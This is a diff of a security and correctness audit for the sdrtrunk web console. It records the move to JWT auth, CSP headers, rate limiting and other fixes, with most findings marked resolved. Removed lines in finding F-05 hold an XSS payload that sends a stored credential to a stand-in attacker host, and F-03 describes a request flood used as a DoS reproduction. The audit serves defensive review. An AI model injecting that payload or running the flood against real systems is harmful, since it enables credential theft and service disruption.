@@ -2,6 +2,7 @@
 
 **Branch:** `feat/web-console`  
 **Audit Date:** 2025-07-16  
+**Status Refresh:** 2026-04-06 (hook extraction, client migration, F-15/F-16 resolution)  
 **Auditor:** GitHub Copilot (source review)  
 **Canonical Reference:** `WEB_PLATFORM_PLAN.md`  
 
@@ -21,7 +22,7 @@ This audit covers the full sdrtrunk web console implementation — browser layer
 
 **Audit type:** combined correctness + release-readiness + security.
 
-Phases 1–6 are treated as the "implemented" target. Phase 7 (JWT, reverse-proxy, E2E) is in-scope for gap recording but out-of-scope for non-completion findings.
+Phases 1–6 plus the shipped Phase 7 security foundation (JWT auth, refresh-cookie flow, CSP) and the baseline Playwright E2E harness are treated as the "implemented" target. Remaining Phase 7 work (reverse-proxy base-path, broader E2E coverage, theme, notifications, shortcuts) is in-scope for gap recording but out-of-scope for non-completion findings.
 
 ---
 
@@ -31,14 +32,14 @@ Phases 1–6 are treated as the "implemented" target. Phase 7 (JWT, reverse-prox
 
 | Layer | Coverage |
 |---|---|
-| Frontend routes | All 22 routes registered in `App.tsx` |
-| REST controllers | All 17 controllers in `web/controller/` |
-| Service facades | All 17 facades in `web/service/` |
+| Frontend routes | All 23 routes registered in `App.tsx` |
+| REST controllers | All 19 controllers in `web/controller/` |
+| Service facades | All 18 facades in `web/service/` |
 | Bridge services | All 6 services in `web/bridge/` |
-| Security | `BasicAuthSecurityConfig`, `MutationRateLimiter`, credential storage |
+| Security | `JwtSecurityConfig`, `MutationRateLimiter`, JWT token lifecycle, CSP |
 | Live transport | STOMP (`/ws/stomp`), binary WS (`/ws/spectrum`), chunked HTTP audio |
 | Exception handling | `GlobalExceptionHandler`, `FxThreadHelper` timeout surface |
-| Persistence | Playlist XML, preferences serialization, `sessionStorage` usage |
+| Persistence | Playlist XML, preferences serialization, in-memory browser auth state |
 | Test infrastructure | All tests in `src/test/java/io/github/dsheirer/web/` |
 
 ### Out-of-Scope
@@ -48,11 +49,11 @@ Phases 1–6 are treated as the "implemented" target. Phase 7 (JWT, reverse-prox
 - Protocol decoders (`module/decode/`)
 - Audio codecs and JMBE native library internals (`audio/`)
 - Desktop Swing/JavaFX GUI
-- Phase 7 items (JWT auth, reverse-proxy base-path, E2E framework, keyboard shortcuts, theme)
+- Remaining Phase 7 items beyond the shipped auth/CSP foundation and baseline Playwright coverage (reverse-proxy base-path, keyboard shortcuts, theme, browser notifications, broader responsive polish)
 
 ### Environment
 
-**Source review only.** No live server was available. All findings are derived from static analysis of source files, plan-vs-implementation comparison, and dependency/contract tracing. No manual UI testing, no API inspection via HTTP, no multi-session or long-running session validation was performed.
+**Source review plus focused runtime validation.** Findings combine static analysis of source files with targeted verification against a live embedded server. Validation included focused Gradle controller tests, regenerated OpenAPI/TypeScript client inspection, frontend production builds, targeted lint on touched frontend files, and Playwright auth/diagnostics browser flows against `http://127.0.0.1:18080`. No multi-session, reverse-proxy, or long-running soak validation was performed.
 
 ### Canonical Documents
 
@@ -71,7 +72,7 @@ Phases 1–6 are treated as the "implemented" target. Phase 7 (JWT, reverse-prox
 | `/` | redirect → `/dashboard` | ✅ Present |
 | `/dashboard` | `Dashboard` | ✅ Present |
 | `/monitoring` | `NowPlaying` | ✅ Present |
-| `/monitoring/events` | `EventTable` | ❌ **Missing** — route not registered, component not built |
+| `/monitoring/events` | `EventTable` | ✅ Present |
 | `/channels` | `ChannelList` | ✅ Present |
 | `/channels/:id` | `ChannelDetail` | ✅ Present |
 | `/tuners` | `TunerList` | ✅ Present |
@@ -92,7 +93,7 @@ Phases 1–6 are treated as the "implemented" target. Phase 7 (JWT, reverse-prox
 | `/recordings/viewer` | `MessageRecordingViewer` | ✅ Present |
 | `/login` | `Login` | ✅ Present |
 
-**All routes lazy-loaded** via `React.lazy` + `Suspense`. No catch-all `*` → `NotFound` was verified but is expected given `react-router-dom` version.
+**All routes lazy-loaded** via `React.lazy` + `Suspense`, and the route tree includes a catch-all `*` → `NotFound` fallback.
 
 ### 3.2 Backend Controller Inventory
 
@@ -100,9 +101,9 @@ Phases 1–6 are treated as the "implemented" target. Phase 7 (JWT, reverse-prox
 |---|---|---|---|
 | `AliasController` | `/api/v1/aliases` | ✅ Yes | ✅ Present |
 | `AudioController` | `/api/v1/audio` | N/A (reads only) | ✅ Present |
-| `BroadcastController` | `/api/v1/broadcasts` | ❌ **No** | ✅ Present / **rate-limit gap** |
+| `BroadcastController` | `/api/v1/broadcasts` | ✅ Yes | ✅ Present |
 | `CalibrationController` | `/api/v1/calibration` | ✅ Yes | ✅ Present |
-| `ChannelController` | `/api/v1/channels` | ❌ **No** | ✅ Present / **rate-limit gap** |
+| `ChannelController` | `/api/v1/channels` | ✅ Yes | ✅ Present |
 | `ChannelMapController` | `/api/v1/channel-maps` | ✅ Yes | ✅ Present |
 | `DiagnosticsController` | `/api/v1/diagnostics` | N/A (reads + report gen) | ✅ Present |
 | `IconController` | `/api/v1/icons` | ✅ Yes | ✅ Present |
@@ -113,19 +114,19 @@ Phases 1–6 are treated as the "implemented" target. Phase 7 (JWT, reverse-prox
 | `PreferenceController` | `/api/v1/preferences` | ✅ Yes | ✅ Present |
 | `RecordingController` | `/api/v1/recordings` | N/A (reads + decode) | ✅ Present |
 | `SpectrumController` | `/api/v1/spectrum` | N/A (reads only) | ✅ Present |
-| `SystemController` | `/api/v1/system` | Partial | ✅ Present / **resource endpoint missing** |
+| `SystemController` | `/api/v1/system` | Partial | ✅ Present |
 | `TunerController` | `/api/v1/tuners` | ✅ Yes | ✅ Present |
-| `EventController` | `/api/v1/events` | — | ❌ **Missing** |
+| `EventController` | `/api/v1/events` | N/A (reads only) | ✅ Present |
 
 ### 3.3 Service Facade Inventory
 
-All 17 service facades in `web/service/` are present. The plan's `CallService` equivalent is handled inside `WebEventBridgeService`. `MessageRecordingService` is present as an extension not in the original plan table.
+All 18 service facades in `web/service/` are present. `EventService` now provides the retained global decode-event history behind `GET /api/v1/events`. `MessageRecordingService` remains present as an extension not in the original plan table.
 
 ### 3.4 Bridge Service Inventory
 
 | Service | STOMP/WS Output | Notes |
 |---|---|---|
-| `WebEventBridgeService` | `/topic/channels/state`, `/topic/events`, `/topic/events/{channelUuid}`, `/topic/calls`, `/topic/tuners/state`, `/topic/system/status`, `/topic/streams` | Does **not** publish `/topic/recordings` |
+| `WebEventBridgeService` | `/topic/channels/state`, `/topic/events`, `/topic/events/{channelUuid}`, `/topic/calls`, `/topic/tuners/state`, `/topic/system/status`, `/topic/streams`, `/topic/recordings` | Publishes new completed recordings as `RecordingDTO` |
 | `WebMapBridgeService` | `/topic/map/entities` | ✅ |
 | `WebSignalBridgeService` | `/topic/channels/signal` | ✅ |
 | `WebAudioService` | Binary WS (audio) via AudioController | Bounded queues (512 incoming, 200/consumer), 5 s keepalive, 30 s orphan audit |
@@ -135,21 +136,18 @@ All 17 service facades in `web/service/` are present. The plan's `CallService` e
 **Published by controller directly (not bridge):**
 - `/topic/jmbe/status` — published inside `JmbeController` during install flow
 
-**Plan-specified but absent:**
-- `/topic/recordings` — not published anywhere in the codebase
-
 ### 3.5 Live Transport Summary
 
 | Transport | Path | Frame / Protocol | Auth | Backpressure |
 |---|---|---|---|---|
-| STOMP / SockJS | `/ws/stomp` | JSON over STOMP 1.2 | Unauthenticated (by design, LAN) | None — STOMP is fire-and-forget |
-| Spectrum binary WS | `/ws/spectrum?tunerId=` | int64 centerFreq, float32 sampleRate, uint16 binCount, float32[] bins | Unauthenticated | Reference-counted sessions |
-| Chunked audio | `/api/v1/audio/stream/{channelUuid}` | MP3 chunks (chunked transfer) | HTTP Basic | 200-chunk bounded queue per consumer |
-| Chunked audio (mix) | `/api/v1/audio/stream/all` | MP3 chunks | HTTP Basic | Same as above |
+| STOMP / SockJS | `/ws/stomp` | JSON over STOMP 1.2 | Endpoint `permitAll`; client sends Bearer when authenticated | None — STOMP is fire-and-forget |
+| Spectrum binary WS | `/ws/spectrum?tunerId=` | int64 centerFreq, float32 sampleRate, uint16 binCount, float32[] bins | Endpoint `permitAll` | Reference-counted sessions |
+| Chunked audio | `/api/v1/audio/stream/{channelUuid}` | MP3 chunks (chunked transfer) | Bearer access token or short-lived query token | 200-chunk bounded queue per consumer |
+| Chunked audio (mix) | `/api/v1/audio/stream/all` | MP3 chunks | Bearer access token or short-lived query token | Same as above |
 
 **Spectrum frame layout** confirmed to match `WEB_PLATFORM_PLAN.md` §Binary WebSocket. Frontend decodes `int64` center frequency via `BigInt`, correct for JavaScript.
 
-**No STOMP heartbeat configured** on client (`heartbeatIncoming`/`heartbeatOutgoing` absent from `stompStore.ts`) or server. STOMP 1.2 default (`0,0`) disables heartbeat entirely.
+**STOMP heartbeat is now configured** at 10-second intervals on both client and server. `stompStore.ts` advertises `heartbeatIncoming`/`heartbeatOutgoing`, and `WebSocketConfiguration` applies the same interval to the SockJS endpoint and simple broker via a dedicated scheduler.
 
 ### 3.6 Persistence Touchpoints
 
@@ -159,31 +157,34 @@ All 17 service facades in `web/service/` are present. The plan's `CallService` e
 | Global preferences | `$SDRTRUNK_HOME/sdrtrunk_preferences.xml` | Jackson XML | Same |
 | Web server password | Inside preferences XML | bcrypt hash | Password must be reset if hash algo changes |
 | Icon files | `$SDRTRUNK_HOME/icons/` | PNG/image files | None |
-| Auth credentials (browser) | `sessionStorage['sdrtrunk.web.basic-auth']` | base64 `user:pass` | Cleared on tab close |
+| Access token (browser) | `authStore.ts` module memory | JWT bearer token | Lost on full page reload |
+| Refresh token | `refresh` cookie | JWT refresh token | `httpOnly`, `SameSite=Strict`, rotated on refresh |
 
 ---
 
 ## 4. Audit Method
 
-The audit was performed entirely by static source analysis. The following methods were applied across all in-scope artefacts:
+The audit combined source analysis with focused runtime validation. The following methods were applied across all in-scope artefacts:
 
-1. **Full file reads** — all 17 controllers, all 6 bridge services, all key service facades (`AliasService`, `ChannelService`, `WebEventBridgeService`, `WebAudioService`, `WebSpectralService`), all 19 frontend page components, all 4 hooks, all 4 Zustand stores, all of `api/client.ts` (~850 lines).
+1. **Full file reads** — all 19 controllers, all 6 bridge services, all key service facades (`AliasService`, `ChannelService`, `EventService`, `WebEventBridgeService`, `WebAudioService`, `WebSpectralService`), all 20 frontend page components, all 4 hooks, all 4 Zustand stores, all of `api/client.ts` (~850 lines).
 
 2. **Plan-vs-implementation comparison** — every route, controller, STOMP topic, binary WS path, DTO shape, and API contract in `WEB_PLATFORM_PLAN.md` was cross-referenced against the actual implementation.
 
-3. **Security static analysis** — `BasicAuthSecurityConfig`, `MutationRateLimiter`, `WebConfiguration.addCorsMappings`, `BinaryWebSocketConfiguration`, `GlobalExceptionHandler`, `authStore.ts` (credential storage), `/ws/**` auth exemption, CSP absence, open-redirect guard in `routing.ts`.
+3. **Security static analysis** — `JwtSecurityConfig`, `MutationRateLimiter`, `WebConfiguration.addCorsMappings`, `BinaryWebSocketConfiguration`, `GlobalExceptionHandler`, `authStore.ts` (in-memory token handling), `/ws/**` permitAll posture, CSP policy, open-redirect guard in `routing.ts`.
 
 4. **Thread-model analysis** — `FxThreadHelper.runOnFxThread()` timeout behavior, `GlobalExceptionHandler` exception-to-status mapping, bridge service `Platform.runLater()` dispatch patterns.
 
 5. **Test coverage inventory** — all test files in `src/test/java/io/github/dsheirer/web/controller/` enumerated; gaps against controller inventory documented.
 
-6. **OpenAPI contract review** — `web/specs/openapi.json` existence verified; `npm run generate-api` script present in `package.json` but hand-maintained `client.ts` is the actual source of truth.
+6. **OpenAPI and generated-client review** — `web/specs/openapi.json`, `npm run generate-api`, checked-in `web/src/api/generated/`, and the compatibility wrapper in `web/src/api/client.ts` were compared against backend controllers and refreshed where needed.
+
+7. **Focused runtime validation** — targeted Gradle tests (`AuthControllerTest`, `DiagnosticsControllerTest`, `MutationRateLimitedControllerTest`), `npm run build`, targeted ESLint on touched frontend files, and Playwright auth/diagnostics flows against the live embedded app were executed after the backend/frontend changes landed. A subsequent live-server probe against `http://localhost:18081` (RTL-SDR hardware active, P25 channel decoding) confirmed auth, tuner, channel, events, logs, query-token, and diagnostics-download endpoints all returning correct shapes and status codes. The probe also discovered F-18 (`heapUsedMb: 0` / `heapTotalMb: 0` in `/system/status` and `/system/resources`) and F-19 (CSP `media-src` missing, blocking audio player `blob:` URLs), both of which were fixed and verified in the same session.
 
 **Evidence not collected (limitations):**
-- No live server startup or HTTP API responses
-- No browser session testing (STOMP reconnect, auth token expiry, tab duplication)
+- No reverse-proxy or base-path deployment validation
 - No long-running session or multi-tab concurrency testing
-- No load or rate-limit stress testing
+- No load or distributed rate-limit stress testing
+- No comprehensive live browser coverage beyond the new auth/diagnostics baseline flows
 
 ---
 
@@ -193,273 +194,333 @@ Findings are ordered by severity (Critical → High → Medium → Low → Info)
 
 ---
 
-### F-01 — No React ErrorBoundary
-**Severity:** Critical  
+### F-01 — React ErrorBoundary Coverage Was Missing
+**Severity:** Resolved (was Critical)  
 **Category:** Bug / Design gap  
-**Regression risk:** High  
+**Regression risk:** Low  
 **Security dimension:** No
 
-**Problem:** No `ErrorBoundary` component exists in the codebase. No error boundary wraps route components in `App.tsx` or `AppShell`. React 19 does not automatically recover from render errors; an uncaught exception in any page component renders a blank white screen for the entire application.
+**Status refresh:** Resolved in current codebase.
 
-**Impact:** Complete UI loss for an SDR operator. The only recovery path is a full page reload, which discards any unsaved work. For an embedded LAN tool controlling live SDR hardware, this is a blocking operational risk.
+**Current state:** `components/common/ErrorBoundary.tsx` now exists and `App.tsx` wraps both the authenticated and unauthenticated route trees with it. The authenticated boundary uses `resetKeys={[pathname]}` so navigating to a different route clears captured error state automatically.
 
-**Reproduction path:** Any runtime exception thrown inside a page's `render` / `return` — for example, accessing a property of an undefined `DTO` shape returned by a 404, or a STOMP message arriving with an unexpected shape — will crash the entire app.
+**Impact:** Unhandled render errors now fall back to recovery UI instead of blank-screening the entire application.
 
-**Root cause:** Component specified in plan (`components/common/ErrorBoundary.tsx`) was never implemented.
-
-**Workaround:** None. Full page reload required.
+**Residual risk:** The boundary is app-wide rather than per-route, so a crashing route still replaces the shell until the user retries or navigates away.
 
 ---
 
-### F-02 — No Dirty-Form Protection
-**Severity:** Critical  
+### F-02 — Dirty-Form Protection Was Partial
+**Severity:** Resolved (was Critical)  
 **Category:** Design gap / Data-loss risk  
-**Regression risk:** Medium  
+**Regression risk:** Low  
 **Security dimension:** No
 
-**Problem:** No `useBlocker` hook, no `window.beforeunload` listener, and no navigation guard exists anywhere in the frontend codebase. Any in-progress edit — channel configuration, alias entry, broadcast setup, preference change — is silently discarded when the user navigates away.
+**Status refresh:** Resolved in current codebase.
 
-**Impact:** Data loss on any unsaved form. An operator editing a complex P25 channel configuration who accidentally clicks the sidebar navigates away with no warning and loses all changes.
+**Current state:** The original "no `useBlocker` anywhere" finding is stale. Dirty guards now exist in `ChannelDetail`, `AliasList`, `Broadcasts`, `ChannelMaps`, `TunerList` advanced controls, and the full `Settings` route. Settings now uses the shared `useDirtyGuard` hook at the route level with per-section dirty tracking across application, web, directories, display, calls, recording, mp3, tuners, audio, talkgroups, and JMBE settings.
 
-**Reproduction path:** Open `ChannelDetail`, edit the channel name, click any sidebar item. Changes are discarded silently.
+**Impact:** The audited save-capable editor surfaces now warn before route changes or browser reloads would discard unsaved edits.
 
-**Root cause:** Never implemented. React Router v7's `useBlocker` API is the correct mechanism.
+**Evidence:** The dirty-form implementation now follows a consistent pattern across the previously missing settings surface rather than leaving it as the last major gap.
 
-**Workaround:** None.
+**Residual risk:** Frontend regression coverage is still absent for these navigation guards.
 
 ---
 
-### F-03 — `ChannelController` Mutations Lack Rate Limiting
-**Severity:** High  
+### F-03 — `ChannelController` Mutations Lacked Rate Limiting
+**Severity:** Resolved (was High)  
 **Category:** Security gap  
 **Regression risk:** Low  
 **Security dimension:** Yes
 
-**Problem:** `ChannelController` does not inject or use `MutationRateLimiter`. All mutation endpoints (`POST /channels`, `PUT /channels/{id}`, `DELETE /channels/{id}`, `POST /channels/{id}/start`, `POST /channels/{id}/stop`) are unprotected by per-IP rate limiting.
+**Status refresh:** Resolved in current codebase.
 
-**Impact:** A LAN-accessible actor (or rogue browser context) can flood channel start/stop operations. Channel start/stop goes through `FxThreadHelper.runOnFxThread()` with a 5-second JavaFX-thread lock per request. A flood of start/stop requests will saturate the FX thread and starve the desktop GUI.
+**Current state:** `ChannelController` now injects `MutationRateLimiter` and gates create, update, delete, start, and stop mutations.
 
-**Reproduction path:** Loop `POST /api/v1/channels/{id}/start` at maximum concurrency from any LAN client.
+**Impact:** Per-IP throttling now protects the JavaFX-thread mutation path from simple flood traffic.
 
-**Root cause:** Oversight. All other mutation-heavy controllers (`AliasController`, `TunerController`, `IntegrationController`, etc.) correctly inject `MutationRateLimiter` via `@Autowired`.
-
-**Workaround:** None (firewall the API port on untrusted segments).
+**Evidence:** `ChannelControllerTest` covers 429 responses for rate-limited mutations and a representative allowed-path success case.
 
 ---
 
-### F-04 — `BroadcastController` Mutations Lack Rate Limiting
-**Severity:** High  
+### F-04 — `BroadcastController` Mutations Lacked Rate Limiting
+**Severity:** Resolved (was High)  
 **Category:** Security gap  
 **Regression risk:** Low  
 **Security dimension:** Yes
 
-**Problem:** `BroadcastController` does not inject or use `MutationRateLimiter`. All mutation endpoints (`POST /broadcasts`, `PUT /broadcasts/{id}`, `DELETE /broadcasts/{id}`, `POST /broadcasts/{id}/alias-lists/{name}`, `DELETE /broadcasts/{id}/alias-lists/{name}`) are unprotected.
+**Status refresh:** Resolved in current codebase.
 
-**Impact:** Same FX-thread saturation risk as F-03. Broadcast mutations also involve network streaming state changes that compound the DoS surface.
+**Current state:** `BroadcastController` now injects `MutationRateLimiter` and rate-limits broadcast CRUD plus alias-list assignment changes.
 
-**Root cause:** Oversight, same pattern as F-03.
+**Impact:** Broadcast mutation traffic now shares the same per-IP backpressure as the other mutation-heavy controllers.
 
-**Workaround:** None.
+**Evidence:** `BroadcastControllerTest` covers 429 responses for rate-limited mutations and representative allowed-path success cases.
 
 ---
 
-### F-05 — Auth Credentials Stored in `sessionStorage`
-**Severity:** High  
+### F-05 — Browser Credentials Were Stored in `sessionStorage`
+**Severity:** Resolved (was High)  
 **Category:** Security issue  
 **Regression risk:** Low  
 **Security dimension:** Yes
 
-**Problem:** `authStore.ts` persists the base64-encoded `user:pass` string under the key `sdrtrunk.web.basic-auth` in `window.sessionStorage`. `WEB_PLATFORM_PLAN.md` is explicit: credentials must be stored "in memory only (module-level variable) — never localStorage or sessionStorage."
+**Status refresh:** Resolved in current codebase.
 
-`sessionStorage` survives across the tab's full lifetime and can be read by any JavaScript executing in the same origin — including injected scripts if an XSS vulnerability is present. Beacon-based XSS extraction of `sessionStorage` is a well-known exfiltration path (OWASP A7).
+**Current state:** The frontend now uses JWT auth. `authStore.ts` keeps the access token in module memory only, `AuthController` rotates a `httpOnly; SameSite=Strict` refresh cookie, and active source under `web/src` no longer persists credentials or tokens to `sessionStorage` or `localStorage`.
 
-**Impact:** If any stored XSS (e.g., via user-controlled alias names, talkgroup labels, or channel names rendered into the DOM without sanitisation) is ever introduced, the stored credential is immediately exfiltrated. Even a reflected XSS in a diagnostic log entry would be sufficient.
+**Impact:** Browser Web Storage is no longer an auth secret store, which materially reduces XSS credential-exfiltration risk.
 
-**Reproduction path (theoretical):** Inject `<img onerror="fetch('https://attacker/'+btoa(sessionStorage.getItem('sdrtrunk.web.basic-auth')))" src=x>` into any user-controlled field that is rendered as inner HTML.
-
-**Root cause:** Developer convenience — `sessionStorage` prevents the re-login prompt on page refresh. The correct fix is to store credentials in a module-level closure variable (lost on refresh, user re-prompts) or use the `Credentials Management API`.
-
-**Workaround:** Log out after each session; do not leave authenticated tabs open on shared machines.
+**Residual risk:** `/ws/**` remains intentionally `permitAll` on the server in the LAN deployment model, so WebSocket subscription auth is still a separate hardening question.
 
 ---
 
-### F-06 — No Content-Security-Policy Headers
-**Severity:** High  
+### F-06 — Content-Security-Policy Headers Were Absent
+**Severity:** Resolved (was High)  
 **Category:** Security gap  
 **Regression risk:** Low  
 **Security dimension:** Yes
 
-**Problem:** No CSP headers are set anywhere in the application. Neither `BasicAuthSecurityConfig` nor `WebConfiguration` nor any Tomcat connector configuration adds a `Content-Security-Policy` response header.
+**Status refresh:** Resolved in current codebase.
 
-**Impact:** Without CSP, any injected content (via XSS, injected script tags, or `javascript:` URIs) executes without browser restriction. CSP is the primary browser enforcement layer for XSS mitigation and is explicitly required by the audit playbook.
+**Current state:** `JwtSecurityConfig` applies `Content-Security-Policy` in both the auth-enabled and auth-disabled filter chains. The current policy restricts scripts to same-origin, blocks plugin objects and framing, allows same-origin REST/WebSocket traffic, and explicitly allows the OpenStreetMap tile hosts used by `MapView`.
 
-**Root cause:** Never configured.
+**Impact:** The browser now enforces a meaningful baseline against script injection and framing attacks without breaking map tiles.
 
-**Recommended minimum policy:**
-```
-default-src 'self'; connect-src 'self' ws://localhost:* wss://localhost:*; img-src 'self' data: blob:; script-src 'self'; style-src 'self' 'unsafe-inline'; font-src 'self';
-```
-Note: `'unsafe-inline'` in `style-src` may be required by Tailwind CSS until nonce-based inline styles are threaded through the build.
+**Evidence:** `JwtSecurityConfigTest` covers both the configured directives and header emission.
 
 ---
 
-### F-07 — `/topic/recordings` STOMP Topic Is Dark
-**Severity:** Medium  
+### F-07 — `/topic/recordings` STOMP Topic Was Dark
+**Severity:** Resolved (was Medium)  
 **Category:** Feature gap / Design gap  
 **Regression risk:** Low  
 **Security dimension:** No
 
-**Problem:** `WEB_PLATFORM_PLAN.md` specifies a `/topic/recordings` STOMP topic that the backend publishes when a new recording is completed, and the frontend subscribes to for real-time updates. Neither exists:
+**Status refresh:** Resolved in current codebase.
 
-- `WebEventBridgeService` does not publish to `/topic/recordings`
-- No bridge service or controller publishes to this topic
-- `RecordingList.tsx` has no STOMP subscription; it polls `recordingsApi.getAll()` every 15 seconds
+**Current state:** `WebEventBridgeService` now snapshots the recordings directory and publishes new `RecordingDTO` entries to `/topic/recordings`. `RecordingList.tsx` subscribes to that topic and merges new recordings into the TanStack Query cache while retaining its 15-second poll as a reconciliation fallback.
 
-**Impact:** A newly completed recording takes up to 15 seconds to appear in the recordings list. In a busy trunked system with high call volume, the list will frequently appear stale.
+**Impact:** Newly completed recordings can appear in the library immediately instead of waiting for the next poll interval.
 
-**Root cause:** The recording-completion event hook in the backend was never bridged to a STOMP publisher.
+**Evidence:** `WebEventBridgeServiceTest` now covers the `/topic/recordings` publication path.
+
+**Residual risk:** Out-of-band deletions or renames still depend on the existing periodic poll for eventual reconciliation.
 
 ---
 
 ### F-08 — `EventController` and `EventTable` Not Built
-**Severity:** Medium  
+**Severity:** Resolved (was Medium)  
 **Category:** Feature gap  
 **Regression risk:** Low  
 **Security dimension:** No
 
-**Problem:** The plan specifies:
-- `EventController` at `/api/v1/events` — `GET /events` with query filters (channel, type, date range)
-- `/monitoring/events` route in `App.tsx`
-- `EventTable` page component
+**Status refresh:** Resolved in current codebase.
 
-None of these exist. `eventController.java` is absent from `web/controller/`. The `/monitoring/events` route is not registered in `App.tsx`. No `EventTable` page exists in `web/src/pages/`.
+**Current state:** `EventController` now serves `GET /api/v1/events` with `channel`, `protocol`, `type`, and `since` filters via `EventService`, which aggregates retained decode-event history from active processing chains. The frontend now registers `/monitoring/events`, renders `EventTable`, seeds from the retained REST snapshot, and merges live `/topic/events` batches into the TanStack Query cache.
 
-The `/monitoring` route currently shows `NowPlaying` only. The monitoring section of the application is incomplete.
+**Impact:** Operators now have a dedicated global monitoring history surface instead of relying on per-channel event views only.
 
-**Impact:** Operators have no way to query historical events by filter. They must resort to the raw per-channel event list in `ChannelDetail`.
+**Evidence:** `EventControllerTest` and `EventServiceTest` cover the new endpoint/filtering path, and the frontend build now includes the dedicated `EventTable` chunk.
 
 ---
 
 ### F-09 — `GET /system/resources` Endpoint Missing
-**Severity:** Medium  
+**Severity:** Resolved (was Medium)  
 **Category:** Feature gap / Contract gap  
 **Regression risk:** Low  
 **Security dimension:** No
 
-**Problem:** `WEB_PLATFORM_PLAN.md` specifies `GET /system/resources` (JVM heap, thread counts, CPU load). `SystemController` implements `GET /status` and `GET /info` but has no `/resources` mapping. `client.ts` has no `systemApi.getResources()` method.
+**Status refresh:** Resolved in current codebase.
 
-**Impact:** If any UI component or external consumer depends on this endpoint, it receives a 404. The `Diagnostics` page currently polls `GET /system/status` for metrics — the absence of `/resources` limits the diagnostic surface.
+**Current state:** The original finding was partly stale: `SystemController` and `SystemService` already implemented `GET /api/v1/system/resources`. The remaining gap was the frontend contract. `client.ts` now exposes `systemApi.getResources()`, and `Diagnostics.tsx` now polls `/system/resources` for CPU, heap, and thread metrics while continuing to use `/system/status` for uptime and active-count data.
+
+**Impact:** The dedicated resource snapshot contract is now available to the web UI and external consumers without overloading the broader status endpoint.
 
 ---
 
 ### F-10 — No STOMP Heartbeat Configured
-**Severity:** Medium  
+**Severity:** Resolved (was Medium)  
 **Category:** Operational / Reliability risk  
 **Regression risk:** Low  
 **Security dimension:** No
 
-**Problem:** `stompStore.ts` does not set `heartbeatIncoming` or `heartbeatOutgoing`. STOMP 1.2 default is `0,0` (heartbeat disabled). The Spring STOMP configuration also does not advertise server heartbeat.
+**Status refresh:** Resolved in current codebase.
 
-**Impact:** In any deployment behind an nginx reverse-proxy, HAProxy, or cloud load-balancer with a TCP idle timeout (commonly 60–300 seconds), idle STOMP connections will be silently terminated by the intermediary. The frontend's 5-second reconnect will recover, but there is a window of message loss (typically one STOMP frame per topic per reconnect window) that cannot be recovered because STOMP has no replay semantics. For a busy system this is not observable, but for an idle monitoring session (e.g., overnight logging) it breaks real-time alerting.
+**Current state:** `stompStore.ts` now sets `heartbeatIncoming: 10_000` and `heartbeatOutgoing: 10_000`, and `WebSocketConfiguration` now advertises the same interval on both the SockJS endpoint and the Spring simple broker using a dedicated heartbeat scheduler.
 
-**Recommended fix:** Add `heartbeatIncoming: 10_000, heartbeatOutgoing: 10_000` to the `Client` constructor in `stompStore.ts` and enable `setMessageBroker().setHeartbeatValue(10_000, 10_000)` in the Spring STOMP config.
+**Impact:** Idle STOMP sessions now emit negotiated heartbeats often enough to survive common reverse-proxy idle timeouts without depending solely on reconnect after silent disconnect.
+
+**Residual risk:** Reconnect behavior after real proxy interruption is still only statically reviewed; no live reverse-proxy session test was performed.
 
 ---
 
-### F-11 — TypeScript API Client Is Fully Hand-Maintained
-**Severity:** Medium  
+### F-11 — TypeScript API Client Migration Is Incomplete
+**Severity:** Low (was Medium)  
 **Category:** Structural / Drift risk  
-**Regression risk:** High  
-**Security dimension:** No
-
-**Problem:** `WEB_PLATFORM_PLAN.md` specifies auto-generating the TypeScript client from the OpenAPI spec via `openapi-typescript-codegen`. `npm run generate-api` exists in `package.json` and `openapi-ts.config.ts` is present. However, `web/src/api/client.ts` (~850 lines of hand-written types and API helpers) is the actual source of truth used by all components.
-
-`web/specs/openapi.json` exists but it is not clear whether it is kept current with the backend.
-
-**Impact:** Every new or changed backend endpoint requires manual updates to three places: controller, DTO, and `client.ts`. Several concrete drifts are already present (see F-12 through F-14). Drift will silently compound as Phase 6–7 work continues.
-
-**Recommendation:** Run `npm run generate-api` after every backend change as part of the build process, or integrate it into the Gradle `processResources` task via `exec`.
-
----
-
-### F-12 — `calibrationApi.getStatus()` Path Diverges from Plan
-**Severity:** Low  
-**Category:** Contract gap  
 **Regression risk:** Low  
 **Security dimension:** No
 
-**Problem:** `client.ts` calls `GET /api/v1/calibration/status`. Plan specifies `GET /api/v1/calibration`. `CalibrationController` must be the tie-breaker. If `CalibrationController` uses `@GetMapping("/status")` as a sub-path under `@RequestMapping("/api/v1/calibration")`, then both client and controller agree on the path but the plan is wrong. If the controller uses `@GetMapping` (root), the client is wrong. Whichever source is authoritative, the plan-vs-client-vs-controller triangle needs reconciliation before the OpenAPI spec can be treated as canonical.
+**Problem:** `WEB_PLATFORM_PLAN.md` specifies the generated TypeScript client as the canonical API surface. That workflow is now active: `npm run generate-api` was used to refresh the checked-in SDK under `web/src/api/generated/`, and `web/src/api/client.ts` now routes auth, system, diagnostics, calibration, JMBE, and events calls through generated operations. However, a number of domains remain as hand-maintained compatibility wrappers.
+
+**Progress:** `jmbeApi` (all 4 operations: `getStatus`, `getLatestRelease`, `startDownload`, `setPath`) and `eventsApi` (1 operation: `getAll`) migrated to generated operations in this update. Remaining hand-wrapped domains: `channelsApi`, `tunersApi`, `channelMapsApi`, `aliasesApi`, `broadcastsApi`, `playlistsApi`, `iconsApi`, `preferencesApi`, `radioReferenceApi`, `audioApi`, `recordingsApi`, `mapApi`, `spectrumApi`.
+
+**Impact:** Drift risk continues to reduce as more domains migrate. The residual risk is that unmigrated wrappers can still diverge silently from controllers or the generated spec if future backend changes are not followed by regeneration and wrapper cleanup.
+
+**Recommendation:** Continue migrating the remaining domains to generated operations incrementally. Treat `npm run generate-api` as mandatory whenever backend API or DTO shapes change.
 
 ---
 
-### F-13 — Diagnostics Report Downloads Use POST Instead of GET
-**Severity:** Low  
+### F-12 — Calibration Status Path Drift Was Documentation-Only
+**Severity:** Resolved (was Low)  
+**Category:** Documentation / Contract sync  
+**Regression risk:** Low  
+**Security dimension:** No
+
+**Status refresh:** Resolved in current codebase.
+
+**Current state:** `CalibrationController`, the generated client, the frontend wrapper, and `WEB_PLATFORM_PLAN.md` now agree on `GET /api/v1/calibration/status` as the canonical status endpoint.
+
+**Impact:** Removes one of the concrete plan-vs-client drift signals that originally justified this finding and makes the generated client reliable for this surface.
+
+**Residual risk:** As long as some APIs remain hand-wrapped in `client.ts`, future path changes still need explicit regeneration and review.
+
+---
+
+### F-13 — Diagnostics Report Downloads Now Expose Canonical GET Routes
+**Severity:** Resolved (was Low)  
 **Category:** Contract gap / REST convention  
 **Regression risk:** Low  
